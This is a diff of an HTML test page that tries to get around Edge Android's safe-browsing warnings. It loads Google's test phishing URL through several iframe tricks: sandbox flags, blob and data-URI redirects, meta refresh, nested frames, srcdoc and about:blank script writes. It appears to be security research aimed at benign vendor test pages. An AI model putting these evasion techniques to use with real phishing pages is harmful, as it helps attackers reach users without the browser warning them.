@@ -3,45 +3,77 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>SmartScreen Iframe Auto Test</title>
+<title>Iframe Bypass Test</title>
 <style>
 body{font-family:monospace;padding:10px;background:#111;color:#0f0;font-size:12px}
 h3{color:#ff0;margin:10px 0 4px}
-iframe{width:100%;height:200px;border:2px solid #f00;margin:4px 0}
 .label{color:#f80;margin:4px 0 2px}
+iframe{width:100%;height:220px;border:2px solid #f00;margin:4px 0}
 </style>
 </head>
 <body>
-<h2>SmartScreen Iframe Auto-Load</h2>
-<p>Semua iframe load otomatis. Cek mana yang muncul content vs blocked.</p>
+<h2>Edge Android Iframe Bypass</h2>
 
-<h3>Phishing</h3>
-<div class="label">standard iframe</div>
-<iframe src="https://demo.smartscreen.msft.net/phishingdemo.html"></iframe>
-<div class="label">sandboxed (allow-scripts)</div>
-<iframe sandbox="allow-scripts" src="https://demo.smartscreen.msft.net/phishingdemo.html"></iframe>
-<div class="label">sandboxed (scripts+same-origin)</div>
-<iframe sandbox="allow-scripts allow-same-origin" src="https://demo.smartscreen.msft.net/phishingdemo.html"></iframe>
+<h3>1. Standard</h3>
+<div class="label">no sandbox</div>
+<iframe src="https://testsafebrowsing.appspot.com/s/phishing.html"></iframe>
 
-<h3>Malware</h3>
-<div class="label">standard iframe</div>
-<iframe src="https://demo.smartscreen.msft.net/other/malware.html"></iframe>
-<div class="label">sandboxed (allow-scripts)</div>
-<iframe sandbox="allow-scripts" src="https://demo.smartscreen.msft.net/other/malware.html"></iframe>
+<h3>2. Sandbox variants</h3>
+<div class="label">allow-scripts</div>
+<iframe sandbox="allow-scripts" src="https://testsafebrowsing.appspot.com/s/phishing.html"></iframe>
+<div class="label">allow-scripts allow-same-origin</div>
+<iframe sandbox="allow-scripts allow-same-origin" src="https://testsafebrowsing.appspot.com/s/phishing.html"></iframe>
+<div class="label">allow-scripts allow-forms</div>
+<iframe sandbox="allow-scripts allow-forms" src="https://testsafebrowsing.appspot.com/s/phishing.html"></iframe>
+<div class="label">allow-scripts allow-top-navigation</div>
+<iframe sandbox="allow-scripts allow-top-navigation" src="https://testsafebrowsing.appspot.com/s/phishing.html"></iframe>
 
-<h3>Exploit</h3>
-<div class="label">standard iframe</div>
-<iframe src="https://demo.smartscreen.msft.net/other/exploit.html"></iframe>
-<div class="label">sandboxed (allow-scripts)</div>
-<iframe sandbox="allow-scripts" src="https://demo.smartscreen.msft.net/other/exploit.html"></iframe>
+<h3>3. Blob redirect</h3>
+<iframe id="f-blob"></iframe>
 
-<h3>Malvertising</h3>
-<div class="label">standard iframe</div>
-<iframe src="https://demo.smartscreen.msft.net/other/exploit_frame.html"></iframe>
+<h3>4. Data URI redirect</h3>
+<iframe id="f-data" src="data:text/html,<script>location.href='https://testsafebrowsing.appspot.com/s/phishing.html'</script>"></iframe>
 
-<h3>Suspicious</h3>
-<div class="label">standard iframe</div>
-<iframe src="https://demo.smartscreen.msft.net/other/areyousure.html"></iframe>
+<h3>5. Meta refresh</h3>
+<iframe id="f-meta"></iframe>
+
+<h3>6. Nested iframe</h3>
+<iframe id="f-nested"></iframe>
+
+<h3>7. srcdoc</h3>
+<iframe srcdoc="<script>location.href='https://testsafebrowsing.appspot.com/s/phishing.html'</script>"></iframe>
+
+<h3>8. srcdoc meta refresh</h3>
+<iframe srcdoc="<meta http-equiv='refresh' content='0;url=https://testsafebrowsing.appspot.com/s/phishing.html'>"></iframe>
+
+<h3>9. about:blank + JS write</h3>
+<iframe id="f-about" src="about:blank"></iframe>
+
+<h3>10. Fragment navigation</h3>
+<iframe src="https://testsafebrowsing.appspot.com/s/phishing.html#safe"></iframe>
+
+<script>
+var BAD='https://testsafebrowsing.appspot.com/s/phishing.html';
+
+var b=new Blob(['<script>location.href="'+BAD+'"<\/script>'],{type:'text/html'});
+document.getElementById('f-blob').src=URL.createObjectURL(b);
+
+var m=new Blob(['<meta http-equiv="refresh" content="0;url='+BAD+'">'],{type:'text/html'});
+document.getElementById('f-meta').src=URL.createObjectURL(m);
+
+var inner='<iframe src="'+BAD+'" style="width:100%;height:100%;border:0"></iframe>';
+var n=new Blob([inner],{type:'text/html'});
+document.getElementById('f-nested').src=URL.createObjectURL(n);
+
+setTimeout(function(){
+    var f=document.getElementById('f-about');
+    try{
+        f.contentDocument.open();
+        f.contentDocument.write('<script>location.href="'+BAD+'"<\/script>');
+        f.contentDocument.close();
+    }catch(e){}
+},500);
+</script>
 
 </body>
 </html>
